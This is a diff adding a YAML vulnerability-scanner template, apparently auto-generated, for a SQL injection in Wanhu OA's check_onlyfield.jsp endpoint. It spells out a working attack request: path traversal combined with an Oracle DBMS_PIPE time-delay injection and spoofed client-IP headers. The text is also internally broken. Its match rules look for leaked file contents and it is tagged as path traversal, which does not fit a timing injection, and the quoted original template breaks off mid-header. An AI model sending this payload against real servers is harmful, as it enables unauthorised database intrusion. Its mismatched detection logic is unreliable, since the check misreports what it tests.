@@ -1,0 +1,82 @@
+Id:
+VulnIde: 'vuln-Tss-0090-2'
+Name: '万户OA-check_onlyfield-sqli_poc_wanhuoa-check-onlyfield-sqli'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/defaultroot/iWebOfficeSign/OfficeServer.jsp/../../platform/custom/custom_form/run/checkform/check_onlyfield.jsp?fieldId=1)+AND+9632=DBMS_PIPE.RECEIVE_MESSAGE(CHR(87)||CHR(65)||CHR(109)||CHR(70),3)+AND+(4917=4917'
+    Headers: |-
+      X-Forwarded-For: 127.0.0.1
+      X-Originating-IP: 127.0.0.1
+      X-Remote-Addr: 127.0.0.1
+      X-Remote-IP: 127.0.0.1
+    PostData: |-
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】万户OA-check_onlyfield-sqli_poc_wanhuoa-check-onlyfield-sqli
+
+  id: wanhuoa-check-onlyfield-sqli
+
+  info:
+  name: wanhuoa-check-onlyfield-sqli
+  author: msk
+  severity: high
+
+
+  requests:
+  - raw:
+
+  #ORACEL
+  - |
+  GET /defaultroot/iWebOfficeSign/OfficeServer.jsp/../../platform/custom/custom_form/run/checkform/check_onlyfield.jsp?fieldId=1)+AND+9632=DBMS_PIPE.RECEIVE_MESSAGE(CHR(87)||CHR(65)||CHR(109)||CHR(70),3)+AND+(4917=4917 HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/109.0
+  Accept-Encoding: gzip, deflate
+  X-Forwarded-For: 127.0.0.1
+  X-Originating-IP: 127.0.0.1
+  X-Remote-Addr: 127.0.0.1
+  X-Remote-IP: 127.0.0.1
+  Accept-Language: zh-CN,zh;
+  Accept: */*
+  Connection: close
+
+  - |
+  GET /defaultroot/iWebOfficeSign/OfficeServer.jsp/../../platform/custom/custom_form/run/checkform/check_onlyfield.jsp?fieldId=1)+AND+9632=DBMS_PIPE.RECEIVE_MESSAGE(CHR(87)||CHR(65)||CHR(109)||CHR(70),6)+AND+(4917=4917 HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/109.0
+  Accept-Encoding: gzip, deflate
+  X-Forwarded-For: 127.0.0.1
+  X-Originating-IP: 127
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-2681）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
